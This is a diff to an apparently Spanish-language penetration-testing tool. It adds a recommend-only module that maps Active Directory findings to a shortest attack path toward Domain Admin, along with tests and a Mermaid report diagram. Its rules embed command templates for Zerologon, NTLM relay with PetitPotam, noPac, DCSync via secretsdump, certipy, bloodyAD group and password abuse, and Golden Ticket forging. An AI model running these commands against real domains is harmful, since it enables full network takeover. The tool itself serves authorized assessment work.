@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.11.0"
+__version__ = "2.12.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -1180,6 +1180,206 @@ def _coverage_ledger(services, has_creds, crawl, nikto, cms_scan, nuclei, fuzz, 
     findings += [("info", g) for g in gaps]
     return {"proto": "coverage", "title": "Cobertura — qué NO se comprobó", "ports": [], "steps": [],
             "findings": findings, "next": [], "missing": [], "phase": "coverage"}
+
+
+# ───────────────────── Reasoner de caminos AD (grafo de ataque, v2.12.0) ─────────────────────
+# Del hallazgo al CAMINO: construye un grafo dirigido (nodo)-[abuso]->(nodo) SOLO a partir de los
+# hallazgos que palantir YA emitió (no re-escanea, no toca la red) y calcula el camino más corto
+# desde el foothold actual (anónimo, o con la credencial aportada) hasta el compromiso de dominio.
+# Recommend-only: describe la cadena de pasos con su comando; NUNCA la ejecuta. Grafo diminuto →
+# Dijkstra a mano (sin neo4j), puro y testeable. Nodos canónicos:
+#   "anon"   — foothold sin credencial (sesión nula/anónima).
+#   "authed" — tienes (o puedes obtener) una credencial de dominio válida.
+#   "krbtgt" — hash de krbtgt recuperado (⇒ Golden Ticket ⇒ dominio).
+#   "DA"     — Domain Admin / compromiso de dominio (sumidero de alto valor).
+# Cada arista nace de un patrón ESTABLE del texto del hallazgo (ver survey de vocabulario): se
+# evitan a propósito los matches laxos que un next-step o una nota de "superficie" dispararían
+# (p. ej. "noPac" aparece en la nota de MAQ → se exige "¡noPac"; "relay reflexivo" en minúsculas es
+# la nota de signing → se exige "relay REFLEXIVO viable", el crítico combinado SMB+MSRPC).
+_AD_TECH_DISP = {
+    "zerologon": "Zerologon", "adcs_esc8": "AD CS ESC8 (relay)", "nopac": "noPac",
+    "dcsync": "DCSync", "golden": "Golden Ticket", "adcs_esc": "AD CS ESCx",
+    "acl_group": "abuso de ACL (grupo)", "acl_account": "abuso de ACL (cuenta)",
+    "priv_group": "grupo privilegiado", "unconstrained": "delegación sin restricciones",
+    "relay_reflexivo": "relay reflexivo", "msol": "MSOL/AADConnect", "asrep": "AS-REP roasting",
+}
+_AD_NODE_DISP = {"anon": "acceso anónimo", "authed": "credencial de dominio",
+                 "krbtgt": "hash de krbtgt", "DA": "Domain Admin"}
+
+
+def _ad_edge_rules(ip):
+    """Reglas (regex sobre el texto del hallazgo, src, dst, tech, peso, título del paso, comandos).
+    peso: menor = más fiable/barato/menos ruidoso. {ip} ya resuelto a la IP del objetivo."""
+    return [
+        (re.compile(r"Zerologon"), "anon", "DA", "zerologon", 1,
+         "Zerologon: resetea la contraseña de máquina del DC → DCSync → Domain Admin",
+         [f"nxc smb {ip} -u '' -p '' -M zerologon",
+          f"# exploit (manual) cve-2020-1472 <DC-NETBIOS> {ip} → luego: impacket-secretsdump -just-dc '<DOMINIO>/<DC$>'@{ip}"]),
+        (re.compile(r"Web Enrollment por HTTP \(ESC8\)"), "anon", "DA", "adcs_esc8", 2,
+         "AD CS ESC8: coacciona al DC y relay NTLM contra Web Enrollment → certificado de la cuenta de máquina del DC → Domain Admin",
+         ["impacket-ntlmrelayx -t http://<CA>/certsrv/certfnsh.asp -smb2support --adcs --template DomainController",
+          f"# + coerción: petitpotam.py <tu-ip> {ip}   (o coercer)"]),
+        (re.compile(r"¡noPac"), "authed", "DA", "nopac", 2,
+         "noPac (CVE-2021-42278/42287): desde una cuenta de dominio estándar, impersona un Domain Admin",
+         [f"noPac.py <DOMINIO>/<user>:<pass> -dc-ip {ip} -dump -impersonate administrator"]),
+        (re.compile(r"DCSync viable|DCSync permitido"), "authed", "krbtgt", "dcsync", 1,
+         "DCSync: vuelca el hash de krbtgt (derechos de replicación) sin ser Domain Admin",
+         [f"impacket-secretsdump '<DOMINIO>/<user>'@{ip} -just-dc-user krbtgt"]),
+        (re.compile(r"AD CS: plantilla\(s\) vulnerable\(s\)"), "authed", "DA", "adcs_esc", 2,
+         "AD CS ESCx: pide un certificado de la plantilla vulnerable como Administrator → autentica → Domain Admin",
+         ["certipy req -u <user>@<DOMINIO> -p <pass> -target <CA> -template <PLANTILLA> -upn administrator@<DOMINIO>",
+          f"certipy auth -pfx administrator.pfx -dc-ip {ip}"]),
+        (re.compile(r"tiene .* sobre '(?:Domain Admins|Enterprise Admins|Administrators)'"), "authed", "DA", "acl_group", 2,
+         "Abuso de ACL: te añades al grupo de alto privilegio sobre el que tienes control",
+         [f"bloodyAD -u <user> -p <pass> -d <DOMINIO> --host {ip} add groupMember 'Domain Admins' <user>"]),
+        (re.compile(r"tiene .* sobre la cuenta 'Administrator'"), "authed", "DA", "acl_account", 2,
+         "Abuso de ACL: resetea la contraseña de una cuenta de alto privilegio y entra como ella",
+         [f"bloodyAD -u <user> -p <pass> -d <DOMINIO> --host {ip} set password 'Administrator' 'NuevaPass123!'"]),
+        (re.compile(r"MIEMBRO de '(?:Backup Operators|Server Operators|Print Operators|DnsAdmins)'"), "authed", "DA", "priv_group", 2,
+         "Grupo privilegiado con privesc a SYSTEM en el DC (SeBackup / servicio / driver / DLL de DNS) → compromiso de dominio",
+         ["# según el grupo: volcar SAM/SECURITY/SYSTEM remotos, reconfigurar un servicio, cargar driver o DLL de DNS — ver la sección del protocolo"]),
+        (re.compile(r"delegación SIN RESTRICCIONES"), "authed", "DA", "unconstrained", 3,
+         "Delegación sin restricciones: coacciona al DC a autenticarse contra ese equipo y captura su TGT",
+         ["# Rubeus monitor en el equipo con delegación + coerción del DC (PrinterBug/PetitPotam)"]),
+        (re.compile(r"relay REFLEXIVO viable"), "authed", "DA", "relay_reflexivo", 3,
+         "Relay reflexivo (SMB signing off + coerción): sesión como la cuenta de MÁQUINA del equipo (Domain Admin si es un DC)",
+         [f"impacket-ntlmrelayx -t smb://{ip} -smb2support   # + coerción del propio equipo"]),
+        (re.compile(r"Sync Server|MSOL/Entra"), "authed", "DA", "msol", 1,
+         "Credencial MSOL_/AADConnect en claro → esa cuenta tiene derechos de DCSync → compromiso total",
+         [f"impacket-secretsdump '<DOMINIO>/MSOL_xxxx:<pass>'@{ip} -just-dc"]),
+        (re.compile(r"AS-REP roastables|hash\(es\) de AS-REP|AS-REP ya volcados"), "anon", "authed", "asrep", 2,
+         "AS-REP roasting: crackea offline el hash de una cuenta sin pre-auth y obtén una credencial de dominio",
+         ["hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt"]),
+    ]
+
+
+def _ad_attack_graph(findings, ip) -> dict:
+    """Grafo {nodes, edges} derivado de los hallazgos. Dedup por (src,dst,tech) quedándose con el
+    de menor peso (orden estable). Añade la arista gratis krbtgt→DA (Golden Ticket) si algo llega a
+    krbtgt. Puro → testeable sin red."""
+    edges: list = []
+    best: dict = {}
+    for sev, text in (findings or []):
+        for rx, src, dst, tech, w, title, cmds in _ad_edge_rules(ip):
+            if rx.search(text or ""):
+                key = (src, dst, tech)
+                if key in best and best[key]["weight"] <= w:
+                    continue
+                e = {"src": src, "dst": dst, "tech": tech, "weight": w, "title": title,
+                     "cmds": list(cmds), "sev": sev, "evidence": text}
+                best[key] = e
+                edges.append(e)
+    if any(e["dst"] == "krbtgt" for e in edges):
+        edges.append({"src": "krbtgt", "dst": "DA", "tech": "golden", "weight": 0,
+                      "title": "Golden Ticket: con el hash de krbtgt forjas tickets para cualquier usuario (Domain Admin)",
+                      "cmds": ["impacket-ticketer -nthash <krbtgt> -domain-sid <SID> -domain <DOMINIO> Administrator"],
+                      "sev": "critica", "evidence": "krbtgt comprometido (DCSync)"})
+    nodes: set = {"anon"}
+    for e in edges:
+        nodes.add(e["src"])
+        nodes.add(e["dst"])
+    return {"nodes": nodes, "edges": edges}
+
+
+def _ad_shortest_path(graph, starts):
+    """Dijkstra (grafo diminuto, pesos no negativos) multi-fuente desde `starts` hasta "DA".
+    Devuelve la lista ordenada de aristas del camino, o None si DA no es alcanzable. Determinista
+    (desempate por peso, tech, dst) para que el drift-lock del informe no parpadee."""
+    adj = {}
+    for e in graph["edges"]:
+        adj.setdefault(e["src"], []).append(e)
+    dist = {}
+    prev = {}
+    for s in starts:
+        if s in graph["nodes"]:
+            dist[s] = 0
+    visited = set()
+    while True:
+        cur = None
+        curd = None
+        for n, d in dist.items():
+            if n not in visited and (curd is None or d < curd):
+                cur, curd = n, d
+        if cur is None:
+            break
+        visited.add(cur)
+        for e in sorted(adj.get(cur, []), key=lambda x: (x["weight"], x["tech"], x["dst"])):
+            nd = curd + e["weight"]
+            dst = e["dst"]
+            if dst not in dist or nd < dist[dst]:
+                dist[dst] = nd
+                prev[dst] = e
+    if "DA" not in dist:
+        return None
+    path = []
+    cur = "DA"
+    while cur in prev:
+        e = prev[cur]
+        path.append(e)
+        cur = e["src"]
+    path.reverse()
+    return path
+
+
+def _ad_path_footprint(findings, ip, has_creds):
+    """Meta-footprint "Camino a Domain Admin" (como _coverage_ledger / _scan_meta_footprint): se
+    renderiza y agrega por la vía normal. Devuelve None si no hay NINGUNA arista AD. Si hay aristas
+    pero no una cadena completa a DA desde el foothold, lo dice honestamente (progreso parcial)."""
+    graph = _ad_attack_graph(findings, ip)
+    if not graph["edges"]:
+        return None
+    starts = {"anon"}
+    if has_creds:
+        starts.add("authed")
+    path = _ad_shortest_path(graph, starts)
+    res = {"proto": "adpath", "title": "Camino a Domain Admin (grafo de ataque)", "ports": [],
+           "steps": [], "findings": [], "next": [], "missing": [], "phase": "adpath"}
+    if not path:
+        techs = ", ".join(_AD_TECH_DISP.get(t, t) for t in sorted({e["tech"] for e in graph["edges"]}))
+        hint = "" if has_creds else " Aporta una credencial de dominio (-u/-p o -H) para abrir el camino autenticado."
+        res["findings"].append(("info",
+            "Camino a Domain Admin: no hay una cadena COMPLETA a DA desde el punto actual con lo "
+            f"detectado.{hint} Abusos AD sueltos encontrados: {techs}."))
+        return res
+    n = len(path)
+    total = sum(e["weight"] for e in path)
+    origen = "una credencial de dominio" if path[0]["src"] == "authed" else "acceso anónimo"
+    cadena = " → ".join(_AD_TECH_DISP.get(e["tech"], e["tech"]) for e in path)
+    res["findings"].append(("critica",
+        f"Camino a Domain Admin en {n} paso(s) (coste {total}) desde {origen}: {cadena} — ruta más "
+        "corta que el grafo encontró a partir de lo YA detectado. Recommend-only: ejecútala tú paso "
+        "a paso, verificando cada uno."))
+    res["_adpath"] = path   # camino estructurado para el diagrama Mermaid de report.md (clave '_' → no va al JSON)
+    for i, e in enumerate(path, 1):
+        step = f"Paso {i}/{n} [{_AD_TECH_DISP.get(e['tech'], e['tech'])}]: {e['title']}"
+        res["findings"].append(("info", step))
+        _attach_cmd(res, step, e["cmds"])
+    return res
+
+
+def _ad_path_mermaid(path):
+    """Diagrama Mermaid (flowchart) del camino a DA para report.md — lo renderizan GitHub y VS Code;
+    en texto plano se ve como un bloque de código inofensivo. Devuelve la lista de líneas con sus
+    vallas ```mermaid / ```, o [] si no hay camino. Puro; sanea las etiquetas (quita comillas,
+    barras y corchetes que romperían la sintaxis) y no añade dependencias."""
+    if not path:
+        return []
+
+    def _nid(n):   # id de nodo Mermaid: solo alfanumérico y guion bajo
+        return re.sub(r"[^0-9A-Za-z_]", "_", str(n)) or "n"
+
+    def _lbl(s):   # etiqueta: fuera comillas/barras/corchetes; los paréntesis se conservan
+        return re.sub(r'["|\[\]]', "", str(s)).strip() or "?"
+
+    out = ["```mermaid", "flowchart LR"]
+    for e in path:
+        s_id, d_id = _nid(e["src"]), _nid(e["dst"])
+        s_lbl = _lbl(_AD_NODE_DISP.get(e["src"], e["src"]))
+        d_lbl = _lbl(_AD_NODE_DISP.get(e["dst"], e["dst"]))
+        t_lbl = _lbl(_AD_TECH_DISP.get(e["tech"], e["tech"]))
+        out.append(f'    {s_id}["{s_lbl}"] -->|"{t_lbl}"| {d_id}["{d_lbl}"]')
+    out.append("```")
+    return out
 
 
 def version_str(p):
@@ -16334,6 +16534,9 @@ def build_markdown(ip, services, host, footprints, vulns, domains, web_hits, vho
             for s, t in _findings_grouped(fpr["findings"]):
                 # texto de hallazgo = puede traer banner/host no confiable; confianza ortogonal a la sev
                 L.append(f"- **[{s}]** _({_CONF_DISP[_confidence_for(s, t)]})_ {_md_esc(t)}")
+            _mer = _ad_path_mermaid(fpr.get("_adpath"))   # solo el footprint adpath trae '_adpath'; el resto → []
+            if _mer:
+                L += ["", "**Diagrama del camino a Domain Admin:**", ""] + _mer
             if fpr["next"]:
                 L += ["", "**Siguientes pasos:**"]
                 for n in fpr["next"]:
@@ -16736,6 +16939,49 @@ def selftest():
     assert _covudp and "UDP" in _covudptxt and "--crawl" not in _covudptxt and "AUTENTICADO" not in _covudptxt
     # el ledger se agrega/renderiza por la vía normal de footprints
     assert "qué NO se comprobó" in build_html("10.0.0.9", [], {}, [_cov], [], [], {}, [], None, "2026-01-01 00:00")
+
+    # ── Reasoner de caminos AD (v2.12.0): grafo + Dijkstra + meta-footprint "Camino a Domain Admin" ──
+    # DCSync con credencial → authed→krbtgt→DA (2 pasos, coste 1): la cadena canónica.
+    _adg = _ad_attack_graph([("critica", "AD (cred jon): DCSync viable — «jon» tiene DS-Replication-Get-Changes-All sobre el dominio")], "10.0.0.5")
+    assert any(e["tech"] == "dcsync" for e in _adg["edges"]) and any(e["tech"] == "golden" for e in _adg["edges"])
+    _p = _ad_shortest_path(_adg, {"anon", "authed"})
+    assert _p and [e["tech"] for e in _p] == ["dcsync", "golden"]   # krbtgt→DA gratis tras DCSync
+    _adf = _ad_path_footprint([("critica", "AD (cred jon): DCSync viable — tiene DS-Replication-Get-Changes-All")], "10.0.0.5", has_creds=True)
+    assert _adf and _adf["proto"] == "adpath" and _adf["phase"] == "adpath"
+    assert any(s == "critica" and "Camino a Domain Admin en 2 paso" in t for s, t in _adf["findings"])
+    assert _adf["_cmd_for"]   # cada paso lleva su comando colgado por _attach_cmd
+    # Zerologon anónimo → anon→DA en 1 paso, sin credenciales.
+    _z = _ad_path_footprint([("critica", "SMB: Zerologon (CVE-2020-1472, CVSS 10.0) — el DC es VULNERABLE")], "10.0.0.5", has_creds=False)
+    assert _z and any("en 1 paso" in t and "acceso anónimo" in t for s, t in _z["findings"] if s == "critica")
+    # Camino MÁS CORTO: Zerologon (anon, coste 1) gana a noPac (authed, coste 2) aunque haya credencial.
+    _both = [("critica", "SMB: Zerologon ... VULNERABLE"), ("critica", "SMB (cred u): ¡noPac! DC vulnerable a CVE-2021-42278/42287")]
+    _pp = _ad_shortest_path(_ad_attack_graph(_both, "10.0.0.5"), {"anon", "authed"})
+    assert _pp and [e["tech"] for e in _pp] == ["zerologon"] and sum(e["weight"] for e in _pp) == 1
+    # Precisión de reglas (no falsos positivos): la nota de MAQ menciona "noPac" pero NO es "¡noPac".
+    assert not any(e["tech"] == "nopac" for e in _ad_attack_graph([("alta", "AD: MachineAccountQuota = 10 — precondición de noPac/RBCD/Shadow Credentials")], "10.0.0.5")["edges"])
+    # La nota de signing dice "(relay reflexivo)" en minúsculas: NO debe disparar el crítico combinado.
+    assert not any(e["tech"] == "relay_reflexivo" for e in _ad_attack_graph([("media", "SMB: signing NO requerido — ... (relay reflexivo) ...")], "10.0.0.5")["edges"])
+    # Solo AS-REP sin credencial: hay arista (anon→authed) pero NO cadena completa a DA → progreso parcial honesto.
+    _ar = _ad_path_footprint([("alta", "Kerberos: 2 cuenta(s) SIN pre-auth (AS-REP roastables, hash crackeable sin credenciales)")], "10.0.0.5", has_creds=False)
+    assert _ar and not any(s == "critica" for s, _ in _ar["findings"])
+    assert any("no hay una cadena COMPLETA" in t and "AS-REP" in t for _s, t in _ar["findings"])
+    # Sin hallazgos AD → sin footprint.
+    assert _ad_path_footprint([("media", "HTTP 80: cabecera X ausente")], "10.0.0.5", has_creds=True) is None
+    # Determinismo (drift-lock): dos llamadas idénticas dan el mismo camino.
+    assert [e["tech"] for e in _ad_shortest_path(_ad_attack_graph(_both, "10.0.0.5"), {"anon", "authed"})] == \
+           [e["tech"] for e in _ad_shortest_path(_ad_attack_graph(_both, "10.0.0.5"), {"anon", "authed"})]
+    # El meta-footprint se renderiza por la vía normal (HTML).
+    assert "Camino a Domain Admin" in build_html("10.0.0.5", [], {}, [_adf], [], [], {}, [], None, "2026-01-01 00:00")
+    # Diagrama Mermaid del camino (solo report.md): el footprint adpath guarda la ruta en '_adpath'.
+    _mmd = _ad_path_mermaid(_adf.get("_adpath"))
+    assert _mmd and _mmd[0] == "```mermaid" and _mmd[1] == "flowchart LR" and _mmd[-1] == "```"
+    assert any("DCSync" in ln and "krbtgt" in ln for ln in _mmd)          # arista authed→krbtgt
+    assert any("Golden Ticket" in ln and "Domain Admin" in ln for ln in _mmd)   # arista krbtgt→DA
+    assert _ad_path_mermaid(None) == [] and _ad_path_mermaid([]) == []    # sin camino → sin bloque
+    # El bloque Mermaid aparece en report.md (no en el HTML), con el camino dibujado.
+    _mdrep = build_markdown("10.0.0.5", [], {}, [_adf], [], [], {}, [], None, "2026-01-01 00:00")
+    assert "```mermaid" in _mdrep and "Diagrama del camino a Domain Admin" in _mdrep
+    assert "_adpath" not in _mdrep   # la clave interna no se filtra al texto del informe
 
     def fake(product="", version="", extrainfo="", name="http", port=80, tunnel="", banner="", **sc):
         return {"product": product, "version": version, "extrainfo": extrainfo,
@@ -25475,6 +25721,17 @@ def run_one(ip, name, args, folder=None):
     _scan_fp = _scan_meta_footprint(ip, missing=missing, fase2_truncada=_fase2_truncada)
     if _scan_fp:
         footprints.append(_scan_fp)
+    # Reasoner de caminos AD (v2.12.0): del hallazgo al CAMINO. Sobre lo que YA se detectó (no
+    # re-escanea), construye el grafo de ataque y calcula la ruta más corta a Domain Admin desde el
+    # foothold actual. Recommend-only. Otro footprint meta; antes del ledger para que la ruta salga
+    # ANTES del "qué no se comprobó". Se deriva de _all_findings con los footprints ya recogidos.
+    try:
+        _adp_fp = _ad_path_footprint(_all_findings(services, host, footprints, vulns), ip,
+                                     has_creds=bool(args.user or args.user_list or args.creds_file))
+        if _adp_fp:
+            footprints.append(_adp_fp)
+    except Exception as e:
+        _phase_fail("reasoner de caminos AD", e, base)
     # Ledger de cobertura ('ausente ≠ limpio'): qué NO se comprobó y por qué (fase opt-in off,
     # barrido omitido, sin credencial) — para que un informe con pocos hallazgos no se lea como
     # 'objetivo limpio'. Otro footprint meta; se añade antes de render_footprint para que viaje al
